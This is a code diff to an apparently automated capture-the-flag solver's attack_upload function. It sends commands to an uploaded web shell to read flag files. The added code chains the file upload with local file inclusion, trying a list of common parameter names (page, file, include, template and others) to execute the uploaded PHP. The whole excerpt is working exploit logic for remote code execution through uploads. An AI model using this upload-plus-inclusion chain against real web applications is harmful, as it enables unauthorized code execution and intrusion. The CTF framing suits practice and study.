@@ -1853,12 +1853,24 @@ def attack_upload(start, inv, got):
                 if got:
                     return got
                 continue
-            url = urllib.parse.urljoin(base, m.group(0).lstrip("/"))
-            _, _, sb, _ = http(url + "?c=" + urllib.parse.quote(
-                "cat /flag* flag* /flag.txt 2>/dev/null"), note="shell: cat /flag*")
+            rel = m.group(0).lstrip("/")
+            url = urllib.parse.urljoin(base, rel)
+            c = "?c=" + urllib.parse.quote("cat /flag* flag* /flag.txt 2>/dev/null")
+            _, _, sb, _ = http(url + c, note="shell: cat /flag*")
             grab(sb or "", "upload -> RCE")
             if got:
                 return got
+            # Shells' Revenge 2: la dir upload NON esegue PHP -> includi il file
+            # caricato via un parametro LFI (?page=uploads/.../s.php). Chain upload+LFI.
+            inc = c.replace("?", "&", 1)
+            for root in (base + "index.php", base):
+                for pn in ("page", "file", "include", "view", "path", "template",
+                           "doc", "load", "p", "req", "module"):
+                    u = root + "?" + urllib.parse.urlencode({pn: rel}) + inc
+                    _, _, ib, _ = http(u, note=f"include {pn}={rel}")
+                    grab(ib or "", f"upload -> include {pn}")
+                    if got:
+                        return got
     return got
 
 
